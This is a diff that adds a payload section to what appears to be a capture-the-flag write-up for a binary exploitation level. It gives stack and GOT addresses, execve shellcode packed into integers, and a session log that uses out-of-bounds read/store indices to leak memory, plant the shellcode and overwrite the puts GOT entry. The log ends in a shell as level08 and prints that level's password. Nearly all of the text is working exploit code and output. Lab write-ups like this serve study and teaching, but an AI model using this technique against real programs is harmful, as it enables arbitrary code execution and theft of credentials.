@@ -124,3 +124,91 @@ LABEL_13:
   }
 }
 ```
+
+Payload
+
+```
+Buffer addr: 4294956356 hex: 0xffffd544
+Puts addr: 134520852 hex: 0x804a014
+Idx to puts: -1040108876.0
+Payload addr: 4294956360 hex: 0xffffd548
+
+\x31\xc0\x50\x90        2421211185
+\x90\x90\xeb\x04        82546832
+
+\x68\x2f\x2f\x73        1932472168
+\x68\x90\xeb\x04        82546792
+
+\x68\x2f\x62\x69        1768042344
+\x6e\x90\xeb\x04        82546798
+
+\x89\xe3\x89\xc1        3247039369
+\x89\xc2\xeb\x04        82559625
+
+\xb0\x0b\xcd\x80        2160921520
+\x31\xc0\xeb\x04        82559025
+
+\x40\xcd\x80\x90        2424360256
+```
+
+```shell
+Input command: read
+ Index: -9
+ Number at data[4294967287] is 4294956356
+ Completed read command successfully
+Input command: store
+ Number: 2421211185
+ Index: 1
+ Completed store command successfully
+Input command: store
+ Number: 82546832
+ Index: 2
+ Completed store command successfully
+Input command: store
+ Number: 1932472168
+ Index: 4
+ Completed store command successfully
+Input command: store
+ Number: 82546792
+ Index: 5
+ Completed store command successfully
+Input command: store
+ Number: 1768042344
+ Index: 7
+ Completed store command successfully
+Input command: store
+ Number: 82546798
+ Index: 8
+ Completed store command successfully
+Input command: store
+ Number: 3247039369
+ Index: 10
+ Completed store command successfully
+Input command: store
+ Number: 82559625
+ Index: 11
+ Completed store command successfully
+Input command: store
+ Number: 2160921520
+ Index: 13
+ Completed store command successfully
+Input command: store
+ Number: 82559025
+ Index: 14
+ Completed store command successfully
+Input command: store
+ Number: 2424360256
+ Index: 16
+ Completed store command successfully
+Input command: store
+ Number: 4294956360
+ Index: -1040108876
+ Completed store command successfully
+Input command: store
+ Number: 1
+ Index: 0
+$ whoami
+level08
+$ cat /home/users/level08/.pass
+7WJ6jFBzrcjEYXudxnM3kdW7n3qyxR6tk2xGrkSC
+```
